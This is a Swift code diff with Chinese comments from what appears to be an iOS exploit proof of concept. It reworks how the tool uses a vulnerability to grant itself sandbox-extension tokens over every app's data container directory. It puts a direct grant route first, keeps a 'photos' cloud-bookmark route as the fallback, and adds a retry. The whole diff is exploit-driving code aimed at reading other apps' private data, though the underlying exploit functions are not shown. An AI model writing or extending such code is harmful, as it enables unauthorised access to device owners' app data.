@@ -111,12 +111,20 @@ enum Hotd0gChannel {
             log("提示：若设备上 Siri 与听写被关（设置 → Siri 与搜索，或屏幕使用时间有限制），这个服务可能没在跑，开一下再试更稳。")
         }
 
-        // 2. 给应用容器目录领扩展（Photos 路线，Containers 子树全覆盖）。
-        //    这一步才是真章：探测挂了但漏洞方法能回，照样能拿到令牌。
+        // 2. 给应用容器目录领扩展。先走 hd_grant 直路（对容器总目录直接建
+        //    书签领权）——原版 poc 在 iPad 27.2.1 上全通的就是这条路；
+        //    photos 路（FPCarrier 借云盘书签）在这台机上两次把进程崩在
+        //    领权日志格式化里（PAC trap，见 2026-12-13 崩溃报告），降为兜底。
         let containersRoot = "/private/var/mobile/Containers/Data/Application"
-        log("给应用容器目录领访问权…")
-        var grant = call(hd0_photos_grant(containersRoot))
+        log("给应用容器目录领访问权（直路）…")
+        var grant = call(hd0_grant(containersRoot))
         drainLogs(into: log)
+        if grant["ok"] as? Bool != true {
+            let why = grant["error"] as? String ?? grant["state"] as? String ?? "未知原因"
+            log("直路没通（\(why)），换 photos 路（借云盘书签）再试一次…")
+            grant = call(hd0_photos_grant(containersRoot))
+            drainLogs(into: log)
+        }
 
         // 2b. 没打通就整轮重试一次：等服务缓过来、换全新连接，排除偶发。
         if grant["ok"] as? Bool != true {
@@ -129,9 +137,13 @@ enum Hotd0gChannel {
             let conn2OK = conn2["ok"] as? Bool == true
             let conn2Detail = (conn2["control"] ?? conn2["error"] ?? "无") as? String ?? "无"
             log(conn2OK ? "重试连接：成功（\(conn2Detail)）。" : "重试连接：仍无回音（\(conn2Detail)）。")
-            log("重试领权…")
-            grant = call(hd0_photos_grant(containersRoot))
+            log("重试领权（直路优先，photos 路兜底）…")
+            grant = call(hd0_grant(containersRoot))
             drainLogs(into: log)
+            if grant["ok"] as? Bool != true {
+                grant = call(hd0_photos_grant(containersRoot))
+                drainLogs(into: log)
+            }
         }
 
         guard grant["ok"] as? Bool == true else {
